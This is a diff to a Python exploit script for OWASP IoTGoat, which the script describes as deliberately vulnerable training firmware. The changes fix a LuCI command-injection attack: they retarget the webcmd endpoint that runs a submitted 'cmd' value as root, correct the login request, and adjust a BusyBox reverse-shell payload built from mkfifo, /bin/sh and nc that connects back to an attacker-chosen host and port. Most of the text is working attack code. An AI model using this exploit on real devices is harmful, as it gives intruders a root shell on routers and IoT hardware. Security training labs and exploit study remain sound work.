@@ -36,8 +36,10 @@ BANNER = r"""
   Target class: OWASP IoTGoat (deliberately vulnerable training firmware)
 """
 
-# The LuCI controller that is vulnerable to command injection on IoTGoat.
-CMDINJECT_PATH = "/cgi-bin/luci/admin/iotgoat/cmdinject"
+# The LuCI action that is vulnerable on IoTGoat: webcmd() reads the "cmd"
+# form value and runs it directly via io.popen() as root. The "/cmdinject"
+# path is only the template page that POSTs here.
+CMDINJECT_PATH = "/cgi-bin/luci/admin/iotgoat/webcmd"
 LOGIN_PATH = "/cgi-bin/luci"
 
 
@@ -54,7 +56,7 @@ def is_lab_target(host: str) -> bool:
 def reverse_shell_payload(lhost: str, lport: int) -> str:
     """BusyBox/ash-compatible reverse shell, injected after a ';'."""
     return (
-        "; rm -f /tmp/f; mkfifo /tmp/f; "
+        "rm -f /tmp/f; mkfifo /tmp/f; "
         "cat /tmp/f | /bin/sh -i 2>&1 | "
         f"nc {lhost} {lport} > /tmp/f"
     )
@@ -63,7 +65,7 @@ def reverse_shell_payload(lhost: str, lport: int) -> str:
 def login(session, base, username, password):
     """Authenticate to LuCI and keep the sysauth session cookie."""
     data = {"luci_username": username, "luci_password": password}
-    r = session.post(LOGIN_PATH, data=data, allow_redirects=False,
+    r = session.post(base + LOGIN_PATH, data=data, allow_redirects=False,
                      verify=False, timeout=15)
     if "sysauth" in session.cookies.get_dict() or r.status_code in (302, 303):
         print(f"[+] Authenticated to LuCI as '{username}'")
@@ -74,7 +76,7 @@ def login(session, base, username, password):
 
 def inject(session, base, command):
     """Send the injected command to the cmdinject endpoint."""
-    payload = {"host": "127.0.0.1" + command}  # breaks out of the expected cmd
+    payload = {"cmd": command}  # webcmd() runs this directly via io.popen()
     url = base + CMDINJECT_PATH
     print(f"[*] Injecting via {CMDINJECT_PATH}")
     try:
